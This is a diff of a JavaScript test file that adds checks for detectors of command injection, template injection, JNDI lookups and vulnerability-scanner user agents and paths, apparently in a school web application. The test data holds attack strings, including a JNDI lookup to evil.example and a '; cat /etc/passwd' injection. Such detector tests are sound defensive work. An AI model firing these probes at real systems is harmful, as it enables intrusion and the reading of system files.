@@ -6,8 +6,10 @@ import path from 'node:path';
 import {
   createFileIntegrityMonitor,
   detectAdminRoleEscalation,
+  detectCommandOrTemplateInjection,
   detectMassDeleteAnomaly,
   detectPathOrScannerProbe,
+  detectScannerUserAgent,
   detectSqlInjection,
   detectXssPayload,
   evaluateUnauthorizedAccess,
@@ -98,6 +100,20 @@ test('detectXssPayload and inspectBodyThreats catch XSS probes in login payloads
   assert.equal(detectXssPayload('Ahmad Fahrul Abidin, S.Kom'), null);
   assert.equal(detectXssPayload('Nilai > 80 dan < 100 untuk kelas XI TKJ 2'), null);
   assert.equal(inspectBodyThreats({ username: '252610001', note: 'Izin sakit demam' }, '/api/auth/login'), null);
+});
+
+test('detectCommandOrTemplateInjection and detectScannerUserAgent catch exploit probes without false positives', () => {
+  assert.equal(detectCommandOrTemplateInjection('${jndi:ldap://evil.example/a}')?.rule, 'JNDI_INJECTION');
+  assert.equal(detectCommandOrTemplateInjection('; cat /etc/passwd')?.rule, 'CMD_INJECTION');
+  assert.equal(detectCommandOrTemplateInjection('{{7*7}}')?.rule, 'SSTI_PROBE');
+  assert.equal(detectCommandOrTemplateInjection('Materi jaringan kelas XI TKJ 2'), null);
+
+  assert.equal(detectScannerUserAgent('sqlmap/1.8.2#stable (https://sqlmap.org)')?.rule, 'SCANNER_USER_AGENT');
+  assert.equal(detectScannerUserAgent('Nuclei - Open-source project')?.rule, 'SCANNER_USER_AGENT');
+  assert.equal(detectScannerUserAgent('Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0'), null);
+
+  assert.equal(detectPathOrScannerProbe('/actuator/env', '/actuator/env')?.rule, 'CMS_OR_ADMIN_SCANNER');
+  assert.equal(detectPathOrScannerProbe('/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php', '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php')?.rule, 'CMS_OR_ADMIN_SCANNER');
 });
 
 test('evaluateUnauthorizedAccess immediately alerts on student privilege probe and IP 403 bursts', () => {
